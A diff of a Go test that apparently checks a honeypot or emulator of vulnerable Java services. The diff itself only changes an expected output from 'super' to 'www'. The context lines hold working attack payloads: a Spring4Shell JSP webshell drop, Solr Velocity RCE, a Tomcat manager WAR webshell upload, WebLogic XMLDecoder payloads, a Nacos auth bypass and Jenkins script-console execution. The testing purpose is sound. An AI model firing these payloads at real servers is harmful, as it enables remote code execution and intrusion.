@@ -488,12 +488,12 @@ func TestJavaProducts(t *testing.T) {
 	j := []string{"Content-Type", "application/json"}
 	b.check(b.do("POST", "/actuator/gateway/routes/zq", route, j...), 201)
 	b.check(b.do("POST", "/actuator/gateway/refresh", "", j...), 200)
-	b.check(b.get("/actuator/gateway/routes/zq"), 200, super)
+	b.check(b.get("/actuator/gateway/routes/zq"), 200, www)
 	b.check(b.do("DELETE", "/actuator/gateway/routes/zq", ""), 200)
 	b.check(b.get("/actuator/gateway/routes/zq"), 404)
 	drop := "class.module.classLoader.resources.context.parent.pipeline.first."
 	b.do("POST", "/", drop+"pattern="+url.QueryEscape(`%{c2}i if("j".equals(request.getParameter("pwd"))){ java.io.InputStream in = %{c1}i.getRuntime().exec(request.getParameter("cmd")).getInputStream(); int a = -1; byte[] b = new byte[2048]; while((a=in.read(b))!=-1){ out.println(new String(b)); } } %{suffix}i`)+"&"+drop+"suffix=.jsp&"+drop+"directory=webapps/ROOT&"+drop+"prefix=tomcatwar&"+drop+"fileDateFormat=", "suffix", "%>//", "c1", "Runtime", "c2", "<%")
-	b.check(b.get("/tomcatwar.jsp?pwd=j&cmd=id"), 200, super)
+	b.check(b.get("/tomcatwar.jsp?pwd=j&cmd=id"), 200, www)
 
 	b = with(t, "nacos")
 	b.check(b.do("POST", "/nacos/v1/auth/users", "username=zq&password=zq1", "User-Agent", "Nacos-Server"), 200, "create user ok!")
@@ -510,7 +510,7 @@ func TestJavaProducts(t *testing.T) {
 	velocity := core + "/select?q=1&&wt=velocity&v.template=custom&v.template.custom=" + url.QueryEscape(`#set($x='') #set($rt=$x.class.forName('java.lang.Runtime')) #set($ex=$rt.getRuntime().exec('id')) $ex.waitFor()`)
 	b.check(b.get(velocity), 500)
 	b.check(b.do("POST", core+"/config", `{"update-queryresponsewriter":{"startup":"lazy","name":"velocity","class":"solr.VelocityResponseWriter","params.resource.loader.enabled":"true"}}`, j...), 200)
-	b.check(b.get(velocity), 200, super)
+	b.check(b.get(velocity), 200, www)
 
 	b = with(t, "geoserver")
 	b.check(b.get("/geoserver/web/wicket/bookmarkable/org.geoserver.web.demo.MapPreviewPage"), 200, "typeName=sf%3aarchsites&amp;")
@@ -523,7 +523,7 @@ func TestJavaProducts(t *testing.T) {
 	war := zipOf("index.jsp", `<%@ page import="java.util.*,java.io.*"%><% Process p = Runtime.getRuntime().exec(request.getParameter("cmd")); InputStream in = p.getInputStream(); out.println(new DataInputStream(in).readLine()); %>`)
 	form, h := fileForm("deployWar", "zq.war", war)
 	b.check(b.do("POST", "/manager/html/upload", form, append(h, auth...)...), 200, "OK - Deployed application at context path [/zq]")
-	b.check(b.get("/zq/index.jsp?cmd=id"), 200, super)
+	b.check(b.get("/zq/index.jsp?cmd=id"), 200, www)
 	b.check(b.do("PUT", "/manager/text/deploy?path=/zq2", war, append([]string{"Content-Type", "application/octet-stream"}, auth...)...), 200, "OK - Deployed application at context path [/zq2]")
 	b.check(b.get("/manager/text/list", auth...), 200, "/zq:running:0:zq", "/zq2:running:0:zq2")
 	b.check(b.get("/manager/text/undeploy?path=/zq2", auth...), 200, "OK - Undeployed")
@@ -543,13 +543,13 @@ func TestJavaProducts(t *testing.T) {
 		t.Errorf("wls-wsat ran %v", b.commands(r))
 	}
 	b.check(b.do("POST", "/wls-wsat/CoordinatorPortType", `<java><void class="java.lang.Thread" method="currentThread"><void method="getCurrentWork"><void method="getResponse"><void method="getWriter"><void method="write"><string>zq7</string></void></void></void></void></void></java>`, "Content-Type", "text/xml"), 200, "\r\n3\r\nzq7\r\n0\r\n")
-	b.check(b.do("POST", "/wls-wsat/CoordinatorPortType", `<java><class><string>org.slf4j.ext.EventData</string></class></java>`, "Content-Type", "text/xml", "cmd", "id"), 200, super)
+	b.check(b.do("POST", "/wls-wsat/CoordinatorPortType", `<java><class><string>org.slf4j.ext.EventData</string></class></java>`, "Content-Type", "text/xml", "cmd", "id"), 200, www)
 	b.do("POST", "/wls-wsat/CoordinatorPortType", `<java><object class="java.io.PrintWriter"><string>servers/AdminServer/tmp/_WL_internal/bea_wls_internal/9j4dqk/war/zq.jsp</string><void method="println"><string><![CDATA[<%=2*21%>]]></string></void><void method="close"/></object></java>`, "Content-Type", "text/xml")
 	b.check(b.get("/bea_wls_internal/zq.jsp"), 200, "42")
 
 	b = with(t, "jenkins")
 	b.check(b.get("/jenkins/script"), 403, "Authentication required")
-	b.check(b.do("POST", "/jenkins/scriptText", "script="+url.QueryEscape(`println "id".execute().text`), basicAuth("admin", "admin")...), 200, super, "X-Jenkins: "+b.d.Machine.Story.Release("jenkins").Version)
+	b.check(b.do("POST", "/jenkins/scriptText", "script="+url.QueryEscape(`println "id".execute().text`), basicAuth("admin", "admin")...), 200, www, "X-Jenkins: "+b.d.Machine.Story.Release("jenkins").Version)
 	b = with(t, "grafana")
 	b.check(b.get("/grafana/api/health"), 200, `"version": "`+b.d.Machine.Story.Release("grafana").Version+`"`)
 }
